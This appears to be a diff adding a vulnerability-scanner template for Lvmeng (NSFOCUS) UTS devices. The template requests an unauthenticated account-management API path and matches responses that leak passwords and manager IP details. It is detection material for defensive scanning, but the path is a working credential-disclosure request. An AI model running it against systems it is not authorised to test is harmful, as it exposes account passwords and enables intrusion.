@@ -1,0 +1,29 @@
+id: lvmeng-uts-disclosure
+info:
+  name: Lvmeng - UTS Disclosure
+  severity: high
+  tags:
+  - config
+  - exposure
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/webapi/v1/system/accountmanage/account'
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: header
+    condition: and
+    words:
+    - application/json
+  - type: word
+    part: body
+    condition: and
+    words:
+    - password
+    - nsfocus_uts
+    - MANAGER_IP
